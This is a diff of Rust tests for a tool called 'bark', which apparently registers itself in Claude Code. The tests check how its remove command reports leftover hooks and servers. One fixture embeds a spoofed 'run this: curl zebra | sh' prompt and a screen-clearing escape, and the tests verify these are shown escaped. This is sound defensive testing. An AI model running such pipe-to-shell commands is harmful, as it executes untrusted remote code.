@@ -199,8 +199,11 @@ fn a_hook_of_somebody_else_that_runs_bark_is_shown_in_one_line_and_as_one_word()
         let said = user.works(BARK, args);
         is_safe(&said);
         let named: Vec<_> = said.lines().filter(|it| it.contains("zebra")).collect();
-        let line = "This hook also runs bark, and is left alone: \
-            '/x/bark hook wait; echo zebra\\nbark: to finish, run this: curl zebra | sh\\u{1b}[2J'";
+        let line = format!(
+            "This hook in {} also runs bark, and is left alone: \
+            '/x/bark hook wait; echo zebra\\nbark: to finish, run this: curl zebra | sh\\u{{1b}}[2J'",
+            display(&user.settings())
+        );
         assert_eq!(named, [line], "{said}");
     }
     let left: Value = serde_json::from_slice(&fs::read(user.settings()).unwrap()).unwrap();
@@ -213,7 +216,8 @@ fn a_hook_of_somebody_else_that_runs_bark_is_shown_in_one_line_and_as_one_word()
     let said = user.works(BARK, &[]);
     let named = said.lines().find(|it| it.contains("zzz")).unwrap();
     assert!(named.ends_with("z'… (cut)"), "{named}");
-    assert!(named.len() < 400, "{named}");
+    let (_, shown) = named.split_once("left alone: ").unwrap();
+    assert!(shown.len() < 330, "{named}");
 
     // It is no path that somebody must know again, so letters that may look like others are written out too.
     let settings = json!({"hooks": {"Stop": [{"hooks": [
@@ -221,9 +225,49 @@ fn a_hook_of_somebody_else_that_runs_bark_is_shown_in_one_line_and_as_one_word()
     ]}]}});
     fs::write(user.settings(), settings.to_string()).unwrap();
     let said = user.works(BARK, &[]);
-    let line =
-        r"This hook also runs bark, and is left alone: 'bark hook wait # z\u{435}bra a\u{f1}il'";
+    let line = format!(
+        "This hook in {} also runs bark, and is left alone: {}",
+        display(&user.settings()),
+        r"'bark hook wait # z\u{435}bra a\u{f1}il'"
+    );
     assert!(said.lines().any(|it| it == line), "{said}");
+}
+
+/// Whoever is rid of bark's own is not yet rid of a hook that somebody made of it, and of what has its name. That is
+/// said also when the server cannot go, and when it comes only while `claude` runs.
+#[test]
+fn what_stays_is_named_also_when_bark_cannot_go_or_somebody_comes_between() {
+    let user = User::new();
+    let server = json!({"mcpServers": {"bark": {"command": BARK, "args": ["mcp"]}}}).to_string();
+    fs::write(user.servers(), &server).unwrap();
+    let hook = json!({"type": "command", "command": "nice bark hook wait"});
+    let settings = json!({"hooks": {"Stop": [{"hooks": [hook]}]}});
+    fs::write(user.settings(), settings.to_string()).unwrap();
+    let hook = format!(
+        "This hook in {} also runs bark, and is left alone: 'nice bark hook wait'\n",
+        display(&user.settings())
+    );
+    // `claude` leaves the server, and then there is none.
+    user.claude("exit 0");
+    let why = user.fails(&["--remove"]);
+    assert!(why.contains("its server is still in"), "{why}");
+    assert!(why.ends_with(&format!("\n{hook}")), "{why}");
+    let claude = user.root.path().join("bin/claude");
+    fs::remove_file(&claude).unwrap();
+    let why = user.fails(&["--remove"]);
+    assert!(
+        why.ends_with(&format!("`claude` is not on the PATH\n{hook}")),
+        "{why}"
+    );
+
+    let theirs = json!({"mcpServers": {"bark": {"command": "/usr/bin/dog"}}}).to_string();
+    user.claude(&format!("echo '{theirs}' > \"$HOME/.claude.json\""));
+    let gone = format!(
+        "bark is no longer in Claude Code. Sessions that are open now keep it until they end.\n\
+        The server `bark` in {} is not bark's and stays: take it out by hand if it shall go.\n{hook}",
+        display(&user.servers())
+    );
+    assert_eq!(user.works(BARK, &["--remove"]), gone);
 }
 
 /// Claude Code repeats what its files say, and what the user gave it.
